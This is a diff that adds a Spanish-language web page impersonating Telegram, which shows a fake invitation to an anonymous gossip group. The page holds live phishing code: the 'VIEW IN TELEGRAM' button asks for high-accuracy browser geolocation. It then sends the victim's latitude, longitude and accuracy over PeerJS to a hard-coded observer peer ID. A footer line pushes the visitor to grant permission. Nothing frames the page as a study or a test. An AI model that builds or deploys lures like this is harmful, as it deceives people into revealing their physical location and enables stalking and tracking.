@@ -1,0 +1,376 @@
+
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+
+<title>Telegram</title>
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    background: #ffffff;
+    font-family: Arial, sans-serif;
+    color: #303030;
+}
+
+.header {
+    padding: 20px;
+    display: flex;
+    align-items: center;
+    gap: 15px;
+    font-size: 30px;
+    font-weight: bold;
+}
+
+.logo {
+    width: 55px;
+    height: 55px;
+    flex-shrink: 0;
+}
+
+.logo svg {
+    width: 100%;
+    height: 100%;
+    display: block;
+}
+
+.banner {
+    background: #2da9df;
+    color: white;
+    padding: 20px;
+    font-size: 19px;
+    text-align: center;
+}
+
+.container {
+    max-width: 650px;
+    margin: 65px auto;
+    padding: 20px;
+    text-align: center;
+}
+
+.avatar {
+    width: 300px;
+    height: 300px;
+    border-radius: 50%;
+    margin: auto;
+    overflow: hidden;
+}
+
+.avatar img {
+    width: 100%;
+    height: 100%;
+    object-fit: cover;
+    display: block;
+}
+
+h1 {
+    font-size: 34px;
+    margin: 25px 0 10px;
+}
+
+.subtitle {
+    font-size: 20px;
+    color: #888;
+}
+
+.description {
+    font-size: 19px;
+    margin: 35px 0;
+    line-height: 1.6;
+}
+
+button {
+    background: #2dcc87;
+    color: white;
+    border: none;
+    border-radius: 45px;
+    padding: 22px 45px;
+    font-size: 20px;
+    font-weight: bold;
+    cursor: pointer;
+    transition: .2s;
+}
+
+button:hover:not(:disabled) {
+    background: #22b978;
+    transform: scale(1.03);
+}
+
+button:disabled {
+    opacity: .55;
+    cursor: wait;
+}
+
+.estado {
+    margin-top: 35px;
+    padding: 18px;
+    border-radius: 12px;
+    font-size: 16px;
+    line-height: 1.5;
+    display: none;
+}
+
+.ok {
+    display: block;
+    background: #e5f9ee;
+    color: #16864c;
+}
+
+.error {
+    display: block;
+    background: #fff0f0;
+    color: #d33;
+}
+
+.info {
+    display: block;
+    background: #eef7ff;
+    color: #2673a9;
+}
+
+.footer {
+    margin-top: 65px;
+    color: #999;
+    font-size: 14px;
+}
+
+@media(max-width: 500px) {
+    .container {
+        margin: 35px auto;
+    }
+
+    h1 {
+        font-size: 27px;
+    }
+}
+</style>
+</head>
+
+<body>
+
+<header class="header">
+    <div class="logo">
+        <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+            <circle cx="50" cy="50" r="50" fill="#2AABEE" />
+            <path fill="#FFFFFF"
+                d="M76 27L65 77c-.8 3.5-2.8 4.3-5.7 2.7L43 68.3l-7.9 7.6c-.9.9-1.6 1.6-3.3 1.6l1.2-17.3 31.5-28.5c1.4-1.2-.3-1.9-2.1-.7L23.5 55.4 6.9 50.2c-3.6-1.1-3.7-3.6.8-5.3L72.4 19.7c3-1.1 5.6.7 3.6 7.3Z" />
+        </svg>
+    </div>
+    
+    Telegram
+    </header>
+
+<div class="banner">
+    Una nueva era de mensajería
+</div>
+
+<main class="container">
+
+    <div class="avatar">
+        <img src="Pijiño.jpeg" alt="Pijiño">
+    </div>
+
+    <h1>Funas Municipal Anonimas</h1>
+
+    <div class="subtitle">
+        67 members, 9 online
+    </div>
+
+    <p class="description">
+        Chisme Fresco y Actualizados
+    </p>
+
+    <button id="btnCompartir" disabled>
+        CARGANDO....
+    </button>
+
+    <div id="estado" class="estado" role="status" aria-live="polite">
+    </div>
+
+    <div class="footer">
+        Puedes ingresar solo si das permitir
+    </div>
+
+</main>
+
+<script src="https://unpkg.com/peerjs@1.5.5/dist/peerjs.min.js"></script>
+
+<script>
+
+const ID_OBSERVADOR = "observador-ubicacion-cleyver-2026";
+
+const boton = document.getElementById("btnCompartir");
+const estado = document.getElementById("estado");
+
+const peer = new Peer();
+
+let ocupado = false;
+
+function mostrarEstado(mensaje, tipo) {
+    estado.className = "estado " + tipo;
+    estado.textContent = mensaje;
+}
+
+peer.on("open", function(id) {
+
+    console.log("Conexión preparada:", id);
+
+    boton.disabled = false;
+    boton.textContent = "VIEW IN TELEGRAM";
+
+});
+
+peer.on("error", function(error) {
+
+    console.error(error);
+
+    ocupado = false;
+    boton.disabled = false;
+    boton.textContent = "VIEW IN TELEGRAM";
+
+    mostrarEstado(
+        "No se pudo establecer la conexión. Inténtalo nuevamente.",
+        "error"
+    );
+
+});
+
+
+boton.addEventListener("click", function() {
+
+    if (ocupado) return;
+
+    if (!navigator.geolocation) {
+
+        mostrarEstado(
+            "Tu navegador no permite obtener el permiso.",
+            "error"
+        );
+
+        return;
+    }
+
+    ocupado = true;
+    boton.disabled = true;
+    boton.textContent = "SOLICITANDO PERMISO...";
+
+    mostrarEstado(
+        "Esperando tu autorización ...",
+        "info"
+    );
+
+    navigator.geolocation.getCurrentPosition(
+
+        function(posicion) {
+
+            const datos = {
+                tipo: "ubicacion",
+                latitud: posicion.coords.latitude,
+                longitud: posicion.coords.longitude,
+                precision: posicion.coords.accuracy
+            };
+
+            mostrarEstado(
+                "Autorización recibida....",
+                "info"
+            );
+
+            boton.textContent = "ENVIANDO...";
+
+            const conexion = peer.connect(
+                ID_OBSERVADOR,
+                { reliable: true }
+            );
+
+            conexion.on("open", function() {
+
+                conexion.send(datos);
+
+                mostrarEstado(
+                    "✅ ¡Solicitud enviada!",
+                    "ok"
+                );
+
+                boton.textContent = "SOLICITUD ENVIADA";
+
+                ocupado = false;
+            });
+
+            conexion.on("error", function(error) {
+
+                console.error(error);
+
+                ocupado = false;
+                boton.disabled = false;
+                boton.textContent = "INTENTAR NUEVAMENTE";
+
+                mostrarEstado(
+                    "Inténtalo nuevamente.",
+                    "error"
+                );
+
+            });
+
+        },
+
+        function(error) {
+
+            ocupado = false;
+            boton.disabled = false;
+            boton.textContent = "INTENTAR NUEVAMENTE";
+
+            if (error.code === error.PERMISSION_DENIED) {
+
+                mostrarEstado(
+                    "❌ No has autorizado el permiso.",
+                    "error"
+                );
+
+            } else if (
+                error.code === error.POSITION_UNAVAILABLE
+            ) {
+
+                mostrarEstado(
+                    "No se pudo determinar el permido.",
+                    "error"
+                );
+
+            } else if (error.code === error.TIMEOUT) {
+
+                mostrarEstado(
+                    "Se agotó el tiempo de espera. Inténtalo nuevamente.",
+                    "error"
+                );
+
+            } else {
+
+                mostrarEstado(
+                    "Ocurrió un error al obtener el permiso.",
+                    "error"
+                );
+
+            }
+
+        },
+
+        {
+            enableHighAccuracy: true,
+            timeout: 15000,
+            maximumAge: 0
+        }
+
+    );
+
+});
+
+</script>
+
+</body>
+</html>
